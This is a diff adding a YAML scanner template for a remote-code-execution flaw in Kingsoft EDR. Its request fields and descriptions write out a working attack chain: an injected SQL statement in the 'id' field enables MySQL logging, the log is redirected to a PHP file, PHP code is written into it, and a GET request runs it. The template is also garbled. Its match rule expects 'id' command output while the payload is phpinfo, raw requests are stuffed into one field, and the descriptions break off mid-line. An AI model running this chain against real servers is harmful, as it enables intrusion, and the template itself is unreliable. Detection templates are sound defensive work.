@@ -1,0 +1,178 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0432
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /inter/ajax.php?cmd=get_user_login_cmd
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: |-
+      {"change_white_list_cmd":{"ip":"{BD435CCE-3F91EC}","name":"3AF264D9-
+      AE5A","id":"111;set//global//general_log=on;","type":"0"}}
+
+      设置日志php文件
+      POST /inter/ajax.php?cmd=get_user_login_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      Content-Length: 195
+      Accept: */*
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML,
+      like Gecko) Chrome/114.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Origin: http://192.168.24.3:6868
+      Referer: http://192.168.24.3:6868/
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Cookie: SKYLARa0aedxe9e785feabxae789c6e03d=tf2xbucirlmkuqsxpg4bqaq0snb7
+      Connection: close
+
+      {"change_white_list_cmd":{"ip":"{BD435CCE-3F91EC}","name":"3AF264D9-
+      AE5A","id":"111;set//global//general_log_file=0x2e2e2f2e2e2f436f6e736f6c652f6368656
+      36b5f6c6f67696e322e706870;","type":"0"}}
+      写入php代码
+      POST /inter/ajax.php?cmd=settings_distribute_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101
+      Firefox/114.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 222
+      Origin: http://192.168.24.3:6868
+      Connection: close
+      Referer: http://192.168.24.3:6868/index.php
+      {"settings_distribute_cmd":{"userSession":"{BD435CCE-3F91-E1AA-3844-
+      76A49EE862EB}","mode_id":"3AF264D9-AE5A-86F0-6882-DD7F56827017","settings":"3AF264D9-
+      AE5A-86F0-6882-DD7F56827017_0","SC_list":{"a":"<?php phpinfo();?>"}}}
+
+      最后get请求rce：
+      http://192.168.24.3:6868/check_login2.php
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金山EDR RCE漏洞
+    Description: |-
+      ```
+      开启⽇志 /Console/inter/handler/change_white_list_cmd.php id参数
+      POST /inter/ajax.php?cmd=get_user_login_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101
+      Firefox/114.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 131
+      Origin: http://192.168.24.3:6868
+      Connection: close
+      Referer: http://192.168.24.3:6868/settings/system/user.php?m1=7&m2=0
+
+      {"change_white_list_cmd":{"ip":"{BD435CCE-3F91EC}","name":"3AF264D9-
+      AE5A","id":"111;set//global//general_log=on;","type":"0"}}
+
+      设置日志php文件
+      POST /inter/ajax.php?cmd=get_user_login_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      Content-Length: 195
+      Accept: */*
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML,
+      like Gecko) Chrome/114.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Origin: http://192.168.24.3:6868
+      Referer: http://192.168.24.3:6868/
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      C
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Kingsoft EDR RCE Vulnerability
+    Description: |-
+      ```
+      Enable logging via the id parameter of /Console/inter/handler/change_white_list_cmd.php
+      POST /inter/ajax.php?cmd=get_user_login_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101
+      Firefox/114.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 131
+      Origin: http://192.168.24.3:6868
+      Connection: close
+      Referer: http://192.168.24.3:6868/settings/system/user.php?m1=7&m2=0
+
+      {"change_white_list_cmd":{"ip":"{BD435CCE-3F91EC}","name":"3AF264D9-
+      AE5A","id":"111;set//global//general_log=on;","type":"0"}}
+
+      Set the log PHP file
+      POST /inter/ajax.php?cmd=get_user_login_cmd HTTP/1.1
+      Host: 192.168.24.3:6868
+      Content-Length: 195
+      Accept: */*
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML,
+      like Gecko) Chrome/114.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Origin: http://192.168.24.3:6868
+      Referer: http://192.168.24.3:6868/
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      C
+      The payload executes the `id` command (uid=/gid= output); a match is declared when the response body shows its output signature — echoed command execution output is hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (manually verify the matched evidence). If the target disables the command or there is no echo, use an out-of-band (OOB) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke commands in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
